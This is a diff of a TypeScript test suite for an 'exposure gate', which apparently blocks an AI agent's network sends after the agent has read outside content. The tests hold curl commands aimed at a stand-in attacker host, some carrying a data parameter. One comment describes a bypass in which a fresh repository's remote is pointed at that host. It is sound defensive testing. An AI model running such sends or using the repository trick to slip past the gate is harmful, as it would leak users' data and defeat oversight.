@@ -14,6 +14,7 @@ type Exposure = {
     destinations: string[];
     userMentioned: string[];
     approved: string[];
+    ownRepos?: string[];
     createdAt: number;
     expiresAt: number;
   };
@@ -328,49 +329,50 @@ describe('exposure gate: a send after the session read outside content', () => {
         }
       });
 
-      it("fix 1: a leading `cd <repo> &&` makes that repository's remote host known", async () => {
+      it("fix 1: a `cd <repo>` makes that repository's remote host known", async () => {
         const r = repo();
         const here = notRepo();
-        // A repository cloned before the session read anything outside.
-        const before = new Date(Date.now() - 60_000);
-        fs.utimesSync(path.join(r, '.git', 'config'), before, before);
+        // A repository that was checked out when the session first read
+        // outside content is on the record's list (fw#536: the list
+        // replaces the age of the config file).
         mockCheckSessionExposure.mockResolvedValue(
           exposed({
             sources: [{ tool: 'Bash', word: 'issue', at: Date.now() } as never],
             destinations: ['host:git.acme.example'],
+            ownRepos: ['git.acme.example/acme/app'],
           })
         );
         // The command spells the path as a shell does: forward slashes (on
         // Windows a backslash in an unquoted word is an escape).
-        expect(
-          (await bash(`cd ${slash(r)} && curl -s https://git.acme.example/x`, here)).approved
-        ).toBe(true);
-        expect(
-          (await bash('cd ../repo && curl -s https://git.acme.example/x', here)).approved
-        ).toBe(true);
-        // no cd, or a cd joined by `;` or to an unknown folder: still held
+        for (const c of [
+          `cd ${slash(r)} && curl -s https://git.acme.example/x`,
+          'cd ../repo && curl -s https://git.acme.example/x',
+          `cd ${slash(r)}; curl -s https://git.acme.example/x`,
+        ]) {
+          expect((await bash(c, here)).approved, c).toBe(true);
+        }
+        // no cd, or a cd to a folder that is not that repository: still held
         expect((await bash('curl https://git.acme.example/x', here)).approved).toBe(false);
-        expect((await bash(`cd ${slash(r)}; curl https://git.acme.example/x`, here)).approved).toBe(
-          false
-        );
         expect(
           (await bash(`cd ${slash(here)} && curl https://git.acme.example/x`, here)).approved
         ).toBe(false);
+        expect((await bash(`cd "$D" && curl https://git.acme.example/x`, here)).approved).toBe(
+          false
+        );
       });
 
       it('fix 1: a repository set up after the outside read is not trusted', async () => {
+        // `git init r && git -C r remote add origin https://git.acme.example/x`
+        // after reading the issue: its remote names the attacker's host, and
+        // the repository is not on the list taken at the first read.
         mockCheckSessionExposure.mockResolvedValue(
           exposed({
             sources: [{ tool: 'Bash', word: 'issue', at: Date.now() } as never],
             destinations: ['host:git.acme.example'],
-            createdAt: Date.now() - 60_000,
+            ownRepos: [],
           })
         );
-        // `git init r && git -C r remote add origin https://git.acme.example/x`
-        // after reading the issue: its remote names the attacker's host.
         const r = repo();
-        const later = new Date(Date.now() + 1_000);
-        fs.utimesSync(path.join(r, '.git', 'config'), later, later);
         expect(
           (await bash(`cd ${slash(r)} && curl "https://git.acme.example/?d=x"`, notRepo())).approved
         ).toBe(false);
